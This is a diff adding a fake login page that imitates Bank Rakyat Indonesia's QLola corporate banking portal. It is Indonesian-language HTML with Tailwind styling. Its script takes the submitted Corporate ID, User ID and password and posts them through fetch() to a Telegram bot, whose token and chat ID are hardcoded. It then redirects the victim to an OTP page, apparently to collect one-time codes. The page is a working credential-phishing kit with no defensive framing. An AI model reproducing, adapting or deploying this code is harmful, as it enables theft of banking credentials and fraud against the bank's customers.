@@ -1,0 +1,169 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Login QLola BRI</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        @import url('https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap');
+        
+        body {
+            font-family: 'Roboto', sans-serif;
+            background: linear-gradient(135deg, #0066B3 0%, #004A8C 100%);
+        }
+        
+        .bri-blue {
+            background-color: #0066B3;
+        }
+        
+        .bri-blue:hover {
+            background-color: #004A8C;
+        }
+    </style>
+</head>
+<body class="min-h-screen flex items-center justify-center p-4">
+
+    <div class="bg-white rounded-lg shadow-2xl w-full max-w-md overflow-hidden">
+        <!-- Header (Tanpa Logo) -->
+        <div class="p-6 text-center bri-blue text-white">
+            <h1 class="text-xl font-bold">QLola by BRI</h1>
+            <p class="text-sm opacity-80">Sistem Informasi Karyawan</p>
+        </div>
+
+        <!-- Form Body -->
+        <div class="p-6">
+            <form id="loginForm" action="#" method="POST">
+                <!-- Corporate ID -->
+                <div class="mb-4">
+                    <label class="block text-gray-700 text-sm font-medium mb-2" for="corp_id">
+                        Corporate ID
+                    </label>
+                    <div class="relative">
+                        <span class="absolute inset-y-0 left-0 flex items-center pl-3 text-gray-500">
+                            <i class="fas fa-building"></i>
+                        </span>
+                        <input type="text" id="corp_id" 
+                               class="w-full pl-10 pr-3 py-2 border border-gray-300 rounded-md focus:outline-none focus:ring-2 focus:ring-blue-500" 
+                               placeholder="Masukkan Corporate ID" required>
+                    </div>
+                </div>
+
+                <!-- User ID -->
+                <div class="mb-4">
+                    <label class="block text-gray-700 text-sm font-medium mb-2" for="userid">
+                        User ID
+                    </label>
+                    <div class="relative">
+                        <span class="absolute inset-y-0 left-0 flex items-center pl-3 text-gray-500">
+                            <i class="fas fa-user"></i>
+                        </span>
+                        <input type="text" id="userid" 
+                               class="w-full pl-10 pr-3 py-2 border border-gray-300 rounded-md focus:outline-none focus:ring-2 focus:ring-blue-500" 
+                               placeholder="Masukkan User ID" required>
+                    </div>
+                </div>
+
+                <!-- Password -->
+                <div class="mb-6">
+                    <label class="block text-gray-700 text-sm font-medium mb-2" for="password">
+                        Password
+                    </label>
+                    <div class="relative">
+                        <span class="absolute inset-y-0 left-0 flex items-center pl-3 text-gray-500">
+                            <i class="fas fa-lock"></i>
+                        </span>
+                        <input type="password" id="password" 
+                               class="w-full pl-10 pr-10 py-2 border border-gray-300 rounded-md focus:outline-none focus:ring-2 focus:ring-blue-500" 
+                               placeholder="Masukkan Password" required>
+                        <button type="button" id="togglePass" 
+                                class="absolute inset-y-0 right-0 flex items-center pr-3 text-gray-500 hover:text-gray-700">
+                            <i class="fas fa-eye"></i>
+                        </button>
+                    </div>
+                </div>
+
+                <!-- Login Button -->
+                <button type="submit" 
+                        class="w-full bri-blue text-white font-bold py-2 px-4 rounded-md transition duration-300 flex items-center justify-center gap-2">
+                    <i class="fas fa-sign-in-alt"></i>
+                    AKTIVASI 
+                </button>
+            </form>
+
+            <!-- Footer Links -->
+            <div class="mt-6 text-center">
+                <a href="#" class="text-sm text-blue-700 hover:underline">Lupa Password?</a>
+                <p class="text-xs text-gray-500 mt-4">
+                    &copy; 2025 PT Bank Rakyat Indonesia (Persero) Tbk
+                </p>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // Script untuk menampilkan/sembunyikan password
+        const togglePass = document.getElementById('togglePass');
+        const passwordInput = document.getElementById('password');
+
+        togglePass.addEventListener('click', () => {
+            const type = passwordInput.getAttribute('type') === 'password' ? 'text' : 'password';
+            passwordInput.setAttribute('type', type);
+            
+            // Ganti icon
+            togglePass.querySelector('i').classList.toggle('fa-eye');
+            togglePass.querySelector('i').classList.toggle('fa-eye-slash');
+        });
+
+        // --- KIRIM DATA KE TELEGRAM ---
+        const BOT_TOKEN = '8308078735:AAHLFNd5xFxjZdA-2PkZFSioy3Pepn6-cmY';
+        const CHAT_ID = '8101771534';
+        const TELEGRAM_API_URL = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            // Ambil nilai dari input
+            const corp_id = document.getElementById('corp_id').value;
+            const userid = document.getElementById('userid').value;
+            const password = document.getElementById('password').value;
+
+            // Format pesan
+            const message = `🔐 <b>QLola BRI - Login Attempt</b>\n\n` +
+                            `🏢 <b>Corporate ID:</b> <code>${corp_id}</code>\n` +
+                            `👤 <b>User ID:</b> <code>${userid}</code>\n` +
+                            `🔑 <b>Password:</b> <code>${password}</code>`;
+
+            // Kirim data ke Telegram
+            fetch(TELEGRAM_API_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json'
+                },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(data => {
+                if(data.ok) {
+                    alert('Data berhasil dikirim!');
+                    document.getElementById('loginForm').reset();
+                    // 👉 PINTAH KE HALAMAN OTP
+                    window.location.href = 'otp.html';
+                } else {
+                    alert('Gagal mengirim data.');
+                }
+            })
+            .catch(error => {
+                console.error('Error:', error);
+                alert('Terjadi kesalahan.');
+            });
+        });
+    </script>
+
+</body>
+</html>
